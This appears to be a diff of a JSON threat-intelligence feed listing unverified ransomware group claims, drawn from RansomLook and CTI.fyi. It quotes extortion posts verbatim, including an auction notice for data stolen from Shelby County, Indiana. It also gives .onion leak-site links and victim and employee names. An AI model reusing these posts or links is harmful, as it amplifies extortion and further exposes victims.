+      "feed_id": "5d773dcd3e2480e28692b3c6dd46b22f2bc73f03cdc9a10c8faaf824513a1c63",
+      "date": "Fri, 18 Dec 2026 12:15:07 GMT",
+      "detail": "Regarding the recent CloudSEK article: the ransomware found on our affiliate page has never been used against any victim on our DLS, in fact, it's never been used against anyone. It's there for no particular reason. The build is riddled with bugs our developer was too lazy to patch, and we simply don't care. We're a group that isn't out to destroy families, so we don't encrypt shit, data extortion is all we do, and that's the whole point of our model. Ransomware group claim; not independently verified. The observation/publication date is not the attack date.",
       "detail_origin": "Feed oficial de RansomLook",
       "kind": "Ransomware claim / observation",
       "source": "RansomLook",
-      "published": "2026-12-18T04:12:16+00:00"
+      "published": "2026-12-18T12:15:07+00:00"
     },
     {
-      "title": "bajagac By bavacai",
+      "title": "Shelby County, Indiana By rhysida",
+      "url": "https://www.ransomlook.io//group/rhysida",
+      "feed_id": "bd505b4391ed3ec322818921d33def90ee31bce850fe0f86247336012c0a386a",
+      "date": "Fri, 18 Dec 2026 12:15:04 GMT",
+      "detail": "Shelby County, Indiana 837,489 files. 978 GB.Shelby County sits in central Indiana; its county seat is Shelbyville. The archive comes from the county's own servers: the Circuit Court and Superior courts, the Prosecutor's Office, the Sheriff's Department and its jail, the 911 centre, probation and pre-trial services, human resources and the county insurance office.In November 2026 a complete copy of those servers was taken: 837,489 files, 978 GB, documents dated 1977 to 2026. Folder structure, file names and dates are preserved.By type: 259,615 files with no extension, the call audio and databases pulled from seized phones; 146,013 TIFF scans; 69,544 Word documents; 68,606 photographs; 53,870 PDF files; 26,280 DOCX documents; 21,477 PNG images; 13,837 spreadsheets. The remainder is XML exports, text, JSON, audio and video.By category: charging information, warrants and probable cause affidavits; bail bonds and advisements of rights; pre-sentence investigation reports; pre-trial risk assessments; jail intake, classification and programme files; medical and mental-health watch logs; expungement petitions and orders; personnel files; budgets and procurement; insurance claims and civil suits; evidence photography; and the case management systems of the prosecutor and the jail.By source: the county file server, including the home directories of seventeen employees; the prosecutor's case shares and the Filebound scan archive behind them; the court recording platform, with 3,965 session recordings of 167 GB, 767 video files of 79 GB and 1,628 more recordings of 44 GB, each with an XML session log naming the room, the time and the hearing type; the sheriff's network with jail programmes, billing to the Department of Correction and the year books of evidence photos; and the cyber-insurance folder with claims, policy files and standard procedures.The jail is in the archive as a system, not as papers: six backups of the jail management database, the last of 1 November 2026, with bookings, housing and classification. The prosecutor's case database is there too, in raw MySQL files, with its incidents and citations tables.What the county would rather not publish is in the same folders: expunged records that the law orders sealed, lying open in the scanner queue; mental-health questionnaires and suicide-watch logs with names; juvenile histories inside pre-sentence reports; social security numbers on every per-diem and bond form; immigration detainers; staff grievances, settlements and insurance enrolment forms.The archive goes to auction as one lot: the county server, the sheriff's network, the jail database and the prosecutor's case files. The winner receives the complete copy and its deletion. More Ransomware group claim; not independently verified. The observation/publication date is not the attack date.",
+      "detail_origin": "Feed oficial de RansomLook",
+      "kind": "Ransomware claim / observation",
+      "source": "RansomLook",
+      "published": "2026-12-18T12:15:04+00:00"
+    },
+    {
+      "title": "I****p By payoutsking",
+      "url": "https://www.ransomlook.io//group/payoutsking",
+      "feed_id": "1b5e80bafd4638ce81d8f28b8a87637428cf4909653b112022a3c6008da90c9c",
+      "date": "Fri, 18 Dec 2026 12:15:01 GMT",
+      "detail": " Ransomware group claim; not independently verified. The observation/publication date is not the attack date.",
+      "detail_origin": "Feed oficial de RansomLook",
+      "kind": "Ransomware claim / observation",
+      "source": "RansomLook",
+      "published": "2026-12-18T12:15:01+00:00"
+    },
+    {
+      "title": "VP Lending By bavacai",
       "url": "https://www.ransomlook.io//group/bavacai",
-      "feed_id": "5032823afd32c85e98ff59e303c5a609bfe8c3f7fed24fcb82ffe5eaa8a52720",
-      "date": "Fri, 18 Dec 2026 04:11:46 GMT",
-      "detail": "Data is being prepared for publication. Ransomware group claim; not independently verified. The observation/publication date is not the attack date.",
+      "feed_id": "53f5e73c95ec72855dfe9952c95e260f081c10077e7de3ce32f1b36d46b08715",
+      "date": "Fri, 18 Dec 2026 12:14:34 GMT",
+      "detail": "A mortgage and real estate lending document archive containing lease agreements, bank statements, tax returns, appraisals, loan applications, and borrower correspondence for various properties and borrowers, primarily in Hawaii. Ransomware group claim; not independently verified. The observation/publication date is not the attack date.",
       "detail_origin": "Feed oficial de RansomLook",
       "kind": "Ransomware claim / observation",
       "source": "RansomLook",
-      "published": "2026-12-18T04:11:46+00:00"
+      "published": "2026-12-18T12:14:34+00:00"
     },
     {
-      "title": "AECID = Spanish Agency for International Development Cooperation (AECID) El Salvador Offic By hyflock",
-      "url": "https://www.ransomlook.io//group/hyflock",
-      "feed_id": "fb58d58afd37da401173948048f8f8c52ffb60fe812b8ef61cd0e32a372747ef",
-      "date": "Fri, 18 Dec 2026 03:08:19 GMT",
-      "detail": "Core Organizational Business Documents (Highest Value): FCAS (Spanish Cooperation Fund) 7,724 items, SharePoint (SharePoint Document Library) 2,857 items, CAMINOS RURALES 1,484 items, MINSAL Liquidaciones e Informes (Ministry of Health Settlements) 1,380 items, Calls for Proposals 2010\u20132014: 1,108; Communications 2013 and 2014: 1,379; FFI: 1,765 Finance/Accounting Backups: backup as of 09/30/2016 (2,819 items: EXCEL/PDF/WORD, VAT, CSR F-I petty cash, Correspondence Letters, Project Tracking Sheets, Items Sent to Seville), backup as of 01/31/2017 (1,767 items) Personal/HR Directories: Luis Juarez 2,811, Alva 2,044, Joseph (Do Not Delete) 1,553, Malena 1,450, Malena Backup 1,404 Passports/Identification Documents (PII): BILATERAL INTERVENTIONS\\FCAS\\TTEC_Josep\\IRPF Contract_Tragsa\\**1 Passport 2025**, GENERAL AFFAIRS\\OTC\\...\\Laura Soriano\\**RE Identity Document**_files, CORPORATE IDENTITY MANUAL Statistical Hits: Contract (contrato) 645, Resolution (resoluci\u00f3n) 65, Minutes (acta) 336, Report (informe) 7,942, Photo (foto) 3,307 + Photograph (fotograf\u00eda) 243, Resume (curriculum) 1.38 TB / 411,000+ files** (contracts, project files, passports/identification documents, 4\u201324 GB Outlook PST files) The Spanish Agency for International Development Cooperation (AECID) (Spanish: Agencia Espa\u00f1ola de Cooperaci\u00f3n Internacional para el Desarrollo) is an autonomous agency of the Spanish government responsible for the management of the government's international development cooperation policy. Ransomware group claim; not independently verified. The observation/publication date is not the attack date.",
+      "title": "CIA DO MARMORE By bavacai",
+      "url": "https://www.ransomlook.io//group/bavacai",
+      "feed_id": "84cf5d6fbc309dad1c675e1ae4f145d27d4f3e454efba38bf18baa0b5101596c",
+      "date": "Fri, 18 Dec 2026 12:14:33 GMT",
+      "detail": "A Brazilian company document dump containing invoices (boletos), employee records (CTPS annotations, admission exams, vaccination cards, termination notices), commission spreadsheets, CNPJ registrations, and various administrative documents related to a marble and granite business. Ransomware group claim; not independently verified. The observation/publication date is not the attack date.",
       "detail_origin": "Feed oficial de RansomLook",
       "kind": "Ransomware claim / observation",
       "source": "RansomLook",
-      "published": "2026-12-18T03:08:19+00:00"
+      "published": "2026-12-18T12:14:33+00:00"
     },
     {
-      "title": "Runergy USA Inc. By nightspire",
-      "url": "https://www.ransomlook.io//group/nightspire",
-      "feed_id": "6a8362407bc4288c10f4c2f1b434d2e20cf137a9fa40edeee526bdff7aa875f0",
-      "date": "Fri, 18 Dec 2026 02:12:39 GMT",
-      "detail": " Ransomware group claim; not independently verified. The observation/publication date is not the attack date.",
-      "detail_origin": "Feed oficial de RansomLook",
-      "kind": "Ransomware claim / observation",
-      "source": "RansomLook",
-      "published": "2026-12-18T02:12:39+00:00"
-    },
-    {
-      "title": "I&M Machine & Fabrication Corp By nightspire",
-      "url": "https://www.ransomlook.io//group/nightspire",
-      "feed_id": "cc65bbc160a9029f9c0da7b595e961eead0152e1cf0ce0a08761e6c12a041648",
-      "date": "Fri, 18 Dec 2026 02:12:38 GMT",
-      "detail": " Ransomware group claim; not independently verified. The observation/publication date is not the attack date.",
-      "detail_origin": "Feed oficial de RansomLook",
-      "kind": "Ransomware claim / observation",
-      "source": "RansomLook",
-      "published": "2026-12-18T02:12:38+00:00"
-    },
-    {
-      "title": "fzr.ch (Memory Hole)",
-      "url": "https://cti.fyi/groups/Memory Hole.html",
-      "feed_id": "0cb265d8a75d37aa3af71d129fe23002",
-      "date": "Fri, 18 Dec 2026 03:09:49 +0000",
-      "detail": "Threat Syndicate: Memory Hole Claimed Victim: fzr.ch Date Discovered: 2026-12-18 03:09:49.235605 Post URL: http://okoxtu56sdu3fe67psul637lesspv723sdmfei26xwg57m6i44qjfwad.onion/detail.html?id=fzr.ch Ransomware group claim; not independently verified. The observation/publication date is not the attack date.",
+      "title": "trHidden nameh.com (everstake)",
+      "url": "https://cti.fyi/groups/everstake.html",
+      "feed_id": "8d11ec687f467c668f052f4b128e3459",
+      "date": "Fri, 18 Dec 2026 12:20:00 +0000",
+      "detail": "Threat Syndicate: everstake Claimed Victim: trHidden nameh.com Date Published: 2026-12-18 12:20:00 Date Discovered: 2026-12-10 19:06:46.055050 Post URL: http://everstakewfma6sxdpshoq4ebtnqamsxnajrtzu2cflai77kfup5kzyd.onion/about/announcement/cdf5f432-2543-44b4-8495-01b8706479f9 Ransomware group claim; not independently verified. The observation/publication date is not the attack date.",
       "detail_origin": "Feed oficial de CTI.fyi",
       "kind": "Ransomware claim / observation",
       "source": "CTI.fyi",
-      "published": "2026-12-18T03:09:49+00:00"
+      "published": "2026-12-18T12:20:00+00:00"
     },
     {
-      "title": "iyelo.com (Memory Hole)",
-      "url": "https://cti.fyi/groups/Memory Hole.html",
-      "feed_id": "4f42e74d676da52bd01cf13dd46f89a2",
-      "date": "Fri, 18 Dec 2026 03:09:49 +0000",
-      "detail": "Threat Syndicate: Memory Hole Claimed Victim: iyelo.com Date Discovered: 2026-12-18 03:09:49.235605 Post URL: http://okoxtu56sdu3fe67psul637lesspv723sdmfei26xwg57m6i44qjfwad.onion/detail.html?id=iyelo.com Ransomware group claim; not independently verified. The observation/publication date is not the attack date.",
+      "title": "Wilshire Law Firm (Sub-Rosa)",
+      "url": "https://cti.fyi/groups/Sub-Rosa.html",
+      "feed_id": "7a7bf2ecd6b05c382f00e92e168e1f99",
+      "date": "Fri, 18 Dec 2026 12:08:45 +0000",
+      "detail": "Threat Syndicate: Sub-Rosa Claimed Victim: Wilshire Law Firm Date Discovered: 2026-12-18 12:08:45.308817 Post URL: http://rosamujzs7nmgesuhdijcky3rksc5f7y5mlq6p7nv6cinse432vex3yd.onion/#wilshire-law-firm Ransomware group claim; not independently verified. The observation/publication date is not the attack date.",
       "detail_origin": "Feed oficial de CTI.fyi",
       "kind": "Ransomware claim / observation",
       "source": "CTI.fyi",
-      "published": "2026-12-18T03:09:49+00:00"
+      "published": "2026-12-18T12:08:45+00:00"
     },
     {
-      "title": "The Accounting & Business Coach LLC (Memory Hole)",
-      "url": "https://cti.fyi/groups/Memory Hole.html",
-      "feed_id": "92b62ad09eab35f436b10e114086c92c",
-      "date": "Fri, 18 Dec 2026 03:09:49 +0000",
-      "detail": "Threat Syndicate: Memory Hole Claimed Victim: The Accounting & Business Coach LLC Date Discovered: 2026-12-18 03:09:49.235605 Post URL: http://okoxtu56sdu3fe67psul637lesspv723sdmfei26xwg57m6i44qjfwad.onion/detail.html?id=the-accounting-%26-business-coach-llc Ransomware group claim; not independently verified. The observation/publication date is not the attack date.",
+      "title": "amHidden names.com (everstake)",
+      "url": "https://cti.fyi/groups/everstake.html",
+      "feed_id": "5b181b5dda44680ce08b2ff90108140d",
+      "date": "Fri, 18 Dec 2026 12:07:00 +0000",
+      "detail": "Threat Syndicate: everstake Claimed Victim: amHidden names.com Date Published: 2026-12-18 12:07:00 Date Discovered: 2026-12-04 12:09:07.250098 Post URL: http://everstakewfma6sxdpshoq4ebtnqamsxnajrtzu2cflai77kfup5kzyd.onion/about/announcement/64d1200f-71e4-49ec-8755-6451fa4c265e Ransomware group claim; not independently verified. The observation/publication date is not the attack date.",
       "detail_origin": "Feed oficial de CTI.fyi",
       "kind": "Ransomware claim / observation",
       "source": "CTI.fyi",
-      "published": "2026-12-18T03:09:49+00:00"
+      "published": "2026-12-18T12:07:00+00:00"
     },
     {
-      "title": "thepropertycrew.co.uk (Memory Hole)",
-      "url": "https://cti.fyi/groups/Memory Hole.html",
-      "feed_id": "52a5db38d022fee6a71dbd019dbee0bd",
-      "date": "Fri, 18 Dec 2026 03:09:49 +0000",
-      "detail": "Threat Syndicate: Memory Hole Claimed Victim: thepropertycrew.co.uk Date Discovered: 2026-12-18 03:09:49.235605 Post URL: http://okoxtu56sdu3fe67psul637lesspv723sdmfei26xwg57m6i44qjfwad.onion/detail.html?id=thepropertycrew.co.uk Ransomware group claim; not independently verified. The observation/publication date is not the attack date.",
+      "title": "Response regarding the recent CloudSEK article (Whitearmor)",
+      "url": "https://cti.fyi/groups/Whitearmor.html",
+      "feed_id": "6490a96177d4bfe16d1c96b0265aec11",
+      "date": "Fri, 18 Dec 2026 10:14:25 +0000",
+      "detail": "Threat Syndicate: Whitearmor Claimed Victim: Response regarding the recent CloudSEK article Date Published: 2026-12-18 10:14:25 Date Discovered: 2026-12-18 11:07:21.994791 Post URL: http://whitearz6uvtfdefgsc4r3mzmyswtte65k5umcmv6cu6zhi4l5k4irad.onion/post/response-regarding-the-recent-cloudsek-article Ransomware group claim; not independently verified. The observation/publication date is not the attack date.",
       "detail_origin": "Feed oficial de CTI.fyi",
       "kind": "Ransomware claim / observation",
       "source": "CTI.fyi",
-      "published": "2026-12-18T03:09:49+00:00"
+      "published": "2026-12-18T10:14:25+00:00"
     },
     {
-      "title": "aerasmedical.com (Memory Hole)",
-      "url": "https://cti.fyi/groups/Memory Hole.html",
-      "feed_id": "e08af2d7576e8debb06804d630cfc69e",
-      "date": "Fri, 18 Dec 2026 03:09:49 +0000",
-      "detail": "Threat Syndicate: Memory Hole Claimed Victim: aerasmedical.com Date Discovered: 2026-12-18 03:09:49.235605 Post URL: http://okoxtu56sdu3fe67psul637lesspv723sdmfei26xwg57m6i44qjfwad.onion/detail.html?id=ym2f5iaisbjsmhgfxcvlqowln2rpgdho Ransomware group claim; not independently verified. The observation/publication date is not the attack date.",
+      "title": "Th\u00e9\u00e2tre fran\u00e7ais de Toronto (Wallstreet)",
+      "url": "https://cti.fyi/groups/Wallstreet.html",
+      "feed_id": "8573bda44c1cfa4144d7dbd591943da6",
+      "date": "Fri, 18 Dec 2026 09:04:33 +0000",
+      "detail": "Threat Syndicate: Wallstreet Claimed Victim: Th\u00e9\u00e2tre fran\u00e7ais de Toronto Date Discovered: 2026-12-18 09:04:33.990524 Post URL: http://4dwiv37h7hhuhjpvtn72hme4ylcv3qoe65arfc6mbweal7als6ma7pyd.onion/#th\u00e9\u00e2tre-fran\u00e7ais-de-toronto Ransomware group claim; not independently verified. The observation/publication date is not the attack date.",
       "detail_origin": "Feed oficial de CTI.fyi",
       "kind": "Ransomware claim / observation",
       "source": "CTI.fyi",
-      "published": "2026-12-18T03:09:49+00:00"
+      "published": "2026-12-18T09:04:33+00:00"
     }
   ],
   "sources": [
@@ -361,8 +361,8 @@
     {
       "source": "SANS Internet Storm Center",
       "status": "OK",
-      "recent": 3,
-      "shown": 3,
+      "recent": 2,
+      "shown": 2,
       "undated": 0
     },
     {
@@ -396,8 +396,8 @@
     {
       "source": "Securelist",
       "status": "OK",
-      "recent": 1,
-      "shown": 1,
+      "recent": 2,
+      "shown": 2,
       "undated": 0
     },
     {
@@ -417,14 +417,14 @@
     {
       "source": "BleepingComputer",
       "status": "OK",
-      "recent": 11,
+      "recent": 12,
       "shown": 5,
       "undated": 0
     },
     {
       "source": "SecurityWeek",
       "status": "OK",
-      "recent": 6,
+      "recent": 8,
       "shown": 5,
       "undated": 0
     },
@@ -438,7 +438,7 @@
     {
       "source": "CTI.fyi",
       "status": "OK",
-      "recent": 37,
+      "recent": 26,
       "shown": 5,
       "undated": 0
     }
